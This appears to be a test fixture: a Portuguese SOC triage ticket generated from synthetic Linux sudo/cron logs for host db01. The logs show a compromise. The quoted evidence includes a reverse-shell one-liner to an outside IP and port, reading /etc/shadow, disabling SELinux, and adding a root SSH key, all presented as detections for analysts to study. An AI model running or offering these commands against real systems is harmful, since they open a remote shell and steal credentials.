@@ -1,0 +1,99 @@
+9 eventos de criação de processo reconhecidos (Linux: sudo/cron do auth.log/syslog) em 9 linhas
+
+======================================================================
+TICKET DE TRIAGEM — N1 · PROCESSOS                               #001
+Título:  [CRÍTICA] Shell reverso (conexão de controle para o atacante) + Desligando auditoria/firewall/antivírus · host db01
+Data/hora do início: 19/11/2026 23:41:10 BRT     Analista: ____________
+Regra/origem: classificador heurístico de processos (Linux: sudo/cron) · pontuação 24 (maior evento: 7)
+Ativo: db01 · criticidade: (preencher)   Usuário(s): dbops, root, www-data
+
+O QUE ACONTECEU
+Entre 19/11/2026 23:41:10 e 19/11/2026 23:50:00 BRT, 5 processo(s) suspeito(s) rodaram em db01 com dbops, root, www-data. O primeiro foi bash, iniciado por sudo (sudo abrindo terminal de root).
+
+LINHA DO TEMPO (BRT) — só processos com pontos
+- 19/11/2026 23:41:10  +4  sudo → bash: /bin/bash
+- 19/11/2026 23:43:02  +4  sudo → cat: /usr/bin/cat /etc/shadow
+- 19/11/2026 23:44:15  +5  sudo → setenforce: /usr/sbin/setenforce 0
+- 19/11/2026 23:45:30  +4  sudo → tee: /usr/bin/tee -a /root/.ssh/authorized_keys
+- 19/11/2026 23:50:00  +7  cron → bash: bash -i >& /dev/tcp/198.51.100.77/4444 0>&1
+
+ÁRVORE DE PROCESSOS (pai → filho)
+  sudo
+  └─ bash  [23:41:10]  ⚠️ +4
+  └─ cat  [23:43:02]  ⚠️ +4
+  └─ setenforce  [23:44:15]  ⚠️ +5
+  └─ tee  [23:45:30]  ⚠️ +4
+  cron
+  └─ bash  [23:50:00]  ⚠️ +7
+
+EVIDÊNCIAS (fato → por que preocupa → hipótese benigna)
+• [+7] Shell reverso (conexão de controle para o atacante)  —  T1059.004
+    O log mostra: cron: bash -i >& /dev/tcp/198.51.100.77/4444 0>&1  (pelo cron como root)
+    Isso sugere:  O servidor abre uma conexão para fora entregando um terminal ao atacante.
+    Hipótese benigna: Praticamente nenhuma em produção.
+• [+5] Desligando auditoria/firewall/antivírus  —  T1562.001, T1562.004
+    O log mostra: sudo: /usr/sbin/setenforce 0  (via sudo como root)
+    Isso sugere:  Desligar a defesa antes de agir é preparação de ataque.
+    Hipótese benigna: Manutenção planejada, com chamado e janela.
+• [+4] Acesso ao arquivo de senhas (/etc/shadow)  —  T1003.008
+    O log mostra: sudo: /usr/bin/cat /etc/shadow  (via sudo como root)
+    Isso sugere:  O /etc/shadow guarda os hashes das senhas; copiá-lo permite quebrar senhas offline.
+    Hipótese benigna: Auditoria de senhas autorizada.
+• [+4] Chave SSH adicionada (authorized_keys)  —  T1098.004
+    O log mostra: sudo: /usr/bin/tee -a /root/.ssh/authorized_keys  (via sudo como root)
+    Isso sugere:  Uma chave do atacante em authorized_keys permite entrar sem senha, mesmo depois do reset.
+    Hipótese benigna: Administrador cadastrando chave de colega, com chamado.
+• [+2] sudo abrindo terminal de root  —  T1548.003
+    O log mostra: sudo: /bin/bash  (via sudo como root)
+    Isso sugere:  Terminal de root deixa de registrar cada comando no sudo: o que vem depois some do log.
+    Hipótese benigna: Comum entre administradores; importa quem fez e quando.
+• [+2] Tentativa de sudo negada  —  T1548.003
+    O log mostra: sudo: /bin/bash  (via sudo como root)
+    Isso sugere:  Conta tentando virar root sem permissão: pode ser alguém testando a conta roubada.
+    Hipótese benigna: Usuário errando a senha do sudo.
+
+ENRIQUECIMENTO / IOCs (defangados)
+| IOC | Tipo | Fonte consultada | Resultado |
+|---|---|---|---|
+| (nenhum) | SHA256 | — | o syslog não traz hash: os IOCs são os comandos, URLs, arquivos e contas abaixo |
+| 198[.]51[.]100[.]77 | IP externo | AbuseIPDB / VirusTotal | (preencher) |
+| dbops | conta que executou | /etc/passwd, last / dono da conta | (preencher) |
+| root | conta que executou | /etc/passwd, last / dono da conta | (preencher)  ⚠️ mesma conta em: web02 |
+| www-data | conta que executou | /etc/passwd, last / dono da conta | (preencher) |
+
+ESCOPO VERIFICADO
+- Outros hosts com o mesmo hash/URL: (preencher após busca no SIEM/EDR)
+- Houve execução de código suspeito? SIM · roubo de credencial? não visto neste log
+
+CLASSIFICAÇÃO
+- [x] TP  [ ] FP  [ ] Benigno-TP  [ ] Inconclusivo   (TP provável — confirmar com enriquecimento)
+- Severidade: CRÍTICA — justificativa: shell reverso (conexão de controle para o atacante); desligando auditoria/firewall/antivírus
+- ATT&CK: Credential Access → T1003.008 · Execution → T1059.004 · Persistence → T1098.004 · Privilege Escalation → T1548.003 · Defense Evasion → T1562.001 · Defense Evasion → T1562.004
+
+DECISÃO
+- [ ] Fechado — motivo:
+- [x] Escalado ao N2 — horário: ____   🚨 CRÍTICA: escale por telefone/canal de incidente, não só pela fila
+  - O que vi: shell reverso (conexão de controle para o atacante) em db01 (dbops, root, www-data), a partir de 19/11/2026 23:41:10 BRT.
+  - O que já verifiquei: comandos do sudo e do cron do período (teste_processos_linux.log); linha do tempo e árvore acima.
+  - O que não consegui verificar: reputação das URLs, conteúdo dos scripts baixados, comandos rodados SEM sudo, conexões de rede, quem entrou no servidor (veja o notebook de autenticação com o mesmo log).
+  - Por que é relevante: execução maliciosa provável no host.
+  - Recomendação (decisão do N2/N3): avaliar isolamento de db01, bloqueio dos hashes/URLs, remoção das contas/cron/chaves criadas, busca do mesmo padrão em outros hosts.
+
+NÃO VERIFICADO / LACUNAS
+- Este log só mostra comandos rodados com sudo e pelo cron: o que foi digitado sem sudo, rede e arquivos precisam de outras fontes (auditd, EDR, firewall).
+- Sem ProcessId/ParentProcessId: a árvore de processos foi montada só pelo nome do pai.
+
+### 🔎 Extras para estudo
+grep -E 'sudo:|CRON' /var/log/auth.log /var/log/syslog            # todos os comandos com sudo e do cron
+sudo crontab -l -u root; ls -la /etc/cron* /var/spool/cron/crontabs   # tarefas agendadas atuais
+last -i dbops                                                     # de onde e quando a conta entrou
+last -i www-data                                                     # de onde e quando a conta entrou
+SPL: index=linux host="db01" (sourcetype=linux_secure "COMMAND=") OR "CMD (" | table _time host _raw | sort _time
+
+===== RESUMO POR HOST =====
+ Host Severidade  Pontuacao  Suspeitos              Usuarios                       Regras
+ db01    CRÍTICA         24          5 dbops, root, www-data L07, L08, L09, L10, L11, L12
+web02      BAIXA          1          1             ana.admin                          R13
+
+1 ticket(s) gerado(s); 1 host(s) sem ticket (BAIXA ou sem sinais).
+ℹ️ BAIXA (sem ticket, mas dê uma olhada): web02: Comando de reconhecimento (whoami, net, ipconfig...)
